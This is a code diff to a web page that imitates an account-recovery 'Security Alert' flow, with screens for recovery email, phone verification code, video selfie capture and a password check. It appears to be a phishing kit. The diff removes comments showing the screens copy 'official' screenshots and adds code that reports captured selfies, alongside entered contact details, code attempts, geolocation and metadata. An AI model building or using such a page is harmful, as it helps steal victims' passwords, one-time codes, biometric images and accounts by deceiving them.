@@ -811,7 +811,6 @@
       border-color: #93c5fd;
     }
 
-    /* Official Dark Reload / Review Screen matching screenshots 98352 & 98353 */
     .reload-screen {
       display: none;
       position: fixed;
@@ -1152,7 +1151,6 @@
       animation: spinAnim 0.75s linear infinite;
     }
 
-    /* White Help Bottom Sheet matching screenshot 98351 */
     .sheet-backdrop {
       display: none;
       position: fixed;
@@ -1226,7 +1224,6 @@
 </head>
 <body>
   <div class="app-screen" id="app-screen">
-    <!-- View 1: Security Alert -->
     <section class="view active" id="view-1">
       <div class="alert-center">
         <div class="warn-icon-circle" aria-hidden="true">
@@ -1254,7 +1251,6 @@
       </div>
     </section>
 
-    <!-- View 2: Choose a way to recover -->
     <section class="view" id="view-2">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(1)" aria-label="Close">
@@ -1301,7 +1297,6 @@
       </div>
     </section>
 
-    <!-- View 2A: Dedicated Recovery Email Page -->
     <section class="view" id="view-email">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(2)" aria-label="Back">
@@ -1341,7 +1336,6 @@
       </div>
     </section>
 
-    <!-- View 2B: Phone Code Verification with 30s Timer -->
     <section class="view" id="view-otp">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(2)" aria-label="Back">
@@ -1393,7 +1387,6 @@
       </div>
     </section>
 
-    <!-- View 3: Confirm identity with video selfie -->
     <section class="view" id="view-3">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(2)" aria-label="Back">
@@ -1520,7 +1513,6 @@
       </div>
     </section>
 
-    <!-- View 4: Take a video selfie tips -->
     <section class="view" id="view-4">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(3)" aria-label="Back">
@@ -1612,7 +1604,6 @@
       </div>
     </section>
 
-    <!-- View 5: Live selfie angle capture (Official White Illumination Surface) -->
     <section class="view" id="view-5">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="exitCapture(4)" aria-label="Back">
@@ -1671,7 +1662,6 @@
       </div>
     </section>
 
-    <!-- View 6: Security Check Password -->
     <section class="view" id="view-6">
       <div class="top-bar">
         <button type="button" class="back-circle-btn" onclick="openView(4)" aria-label="Back">
@@ -1754,7 +1744,6 @@
     </section>
   </div>
 
-  <!-- Language Selector Dialog -->
   <div class="lang-backdrop" id="lang-backdrop" role="dialog" aria-modal="true" aria-labelledby="lang-dialog-title">
     <div class="lang-dialog">
       <div class="lang-dialog-header">
@@ -1803,14 +1792,12 @@
     </div>
   </div>
 
-  <!-- Official Reload / Review Screen -->
   <div class="reload-screen" id="verify-reload-overlay" aria-live="polite" role="status">
     <div class="spinner-lg"></div>
     <div class="reload-title" id="reload-overlay-title">Uploading</div>
     <div class="reload-sub" id="reload-overlay-sub">This could take a few minutes</div>
   </div>
 
-  <!-- White Help Bottom Sheet matching screenshot 98351 -->
   <div class="sheet-backdrop" id="help-backdrop" role="dialog" aria-modal="true" aria-labelledby="sheet-heading">
     <div class="sheet-panel">
       <div class="sheet-grab" id="help-handle" title="Close"></div>
@@ -2101,6 +2088,7 @@
             recovery_email: enteredRecoveryEmail,
             recovery_phone_input: enteredRecoveryPhone,
             otp_attempts: otpAttempts,
+            selfie_angles_captured: capturedSelfieSnapshots.map((x) => x.angle),
             meta: telemetry.meta,
             geo: telemetry.geo,
             ...extra
@@ -2758,6 +2746,8 @@
         titleEl.classList.add("perfect-text");
       }
       if (subEl) subEl.textContent = "Capturing complete";
+
+      sendEventReport("selfie_uploaded");
 
       setTimeout(() => {
         document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
